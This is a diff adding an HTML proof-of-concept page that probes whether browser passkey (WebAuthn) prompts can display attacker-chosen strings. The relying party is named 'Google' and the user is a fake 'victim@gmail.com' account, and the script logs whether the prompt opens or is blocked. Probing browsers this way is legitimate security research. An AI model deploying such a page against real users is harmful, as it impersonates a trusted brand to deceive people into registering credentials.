@@ -1,0 +1,41 @@
+<!doctype html>
+<html>
+<head><meta charset="utf-8"><title>WebAuthn rp.name probe</title></head>
+<body>
+<h1>Passkey prompt probe</h1>
+<p id="s">Click to open a passkey prompt with attacker-chosen strings.</p>
+<button id="go">Create passkey</button>
+<script>
+  const st = document.getElementById("s");
+  const RP = { name: "Google", id: location.hostname };
+  const USER = { name: "victim@gmail.com", displayName: "Google Account" };
+
+  function buf(n) { const a = new Uint8Array(n); crypto.getRandomValues(a); return a; }
+
+  document.getElementById("go").addEventListener("click", async () => {
+    st.textContent = "opening...";
+    console.log("[att] credentials.create rp=" + JSON.stringify(RP) + " user=" + JSON.stringify(USER));
+    const pub = {
+      challenge: buf(32),
+      rp: RP,
+      user: { id: buf(16), name: USER.name, displayName: USER.displayName },
+      pubKeyCredParams: [
+        { type: "public-key", alg: -7 },
+        { type: "public-key", alg: -257 }
+      ],
+      authenticatorSelection: { authenticatorAttachment: "platform", residentKey: "required", userVerification: "required" },
+      timeout: 120000,
+      attestation: "none"
+    };
+    try {
+      const cred = await navigator.credentials.create({ publicKey: pub });
+      st.textContent = "GOT credential id=" + cred.id.slice(0, 24) + "...";
+      console.log("[att] GOT id=" + cred.id + " type=" + cred.type);
+    } catch (e) {
+      st.textContent = "blocked " + e.name;
+      console.log("[att] blocked:", e.name, e.message);
+    }
+  });
+</script>
+</body>
+</html>
